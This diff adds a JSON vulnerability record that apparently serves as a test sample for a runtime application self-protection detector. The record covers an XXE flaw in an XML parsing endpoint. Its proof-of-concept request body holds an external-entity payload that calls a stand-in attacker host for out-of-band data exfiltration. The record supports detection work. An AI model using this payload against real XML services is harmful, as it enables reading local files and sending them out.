@@ -1,0 +1,21 @@
+{
+  "vuln_id": "VULN-2026-0076",
+  "vuln_type": "xxe",
+  "cwe": "CWE-611",
+  "title": "XML 解析接口 XXE 外带数据",
+  "severity": "critical",
+  "target": {"scheme": "https", "host": "api.example.com", "port": 443},
+  "poc": {
+    "method": "POST",
+    "uri": "https://api.example.com/api/xml/parse",
+    "headers": {
+      "User-Agent": "Mozilla/5.0",
+      "Content-Type": "application/xml",
+      "Referer": "https://api.example.com/"
+    },
+    "query": {},
+    "body": "<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"http://attacker.example.com/oob\">]><foo>&xxe;</foo>",
+    "client_ip": "203.0.113.132"
+  },
+  "description": "变体样本：XXE 外带（OOB）读取本地文件回传攻击者服务器，命中内置特征生成 RASP 检测点"
+}
